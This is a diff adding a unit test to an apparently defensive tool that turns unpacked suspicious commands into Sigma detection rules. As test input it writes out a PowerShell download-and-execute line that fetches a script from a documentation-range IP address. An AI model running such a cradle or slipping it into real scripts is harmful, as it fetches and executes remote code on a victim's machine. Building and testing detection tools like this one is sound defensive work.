@@ -173,6 +173,20 @@ class TestSigmaRuleGenerator(unittest.TestCase):
             self.assertEqual(len(exported), 2)
             self.assertTrue(all(name.endswith(".yml") for name in exported))
 
+    def test_sigma_includes_ipv4_and_hash_iocs_and_escapes_newlines(self):
+        from cmd_unmask.sigma import _format_yaml_scalar
+        from cmd_unmask.unpacker import unmask_command
+
+        sha256 = "a" * 31 + "b" + "c" * 32
+        cmd = f"powershell.exe -NoP -c IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.42/a.ps1'); # {sha256}"
+        verdict = unmask_command(cmd)
+        rule = generate_sigma_rule(verdict)
+        self.assertIsNotNone(rule)
+        yaml_text = render_sigma_yaml(rule)
+        self.assertIn("198.51.100.42", yaml_text)
+        self.assertIn(sha256, yaml_text)
+        self.assertEqual(_format_yaml_scalar("line1\nline2\r\nline3", force_quote=True), "'line1 line2 line3'")
+
 
 if __name__ == "__main__":
     unittest.main()
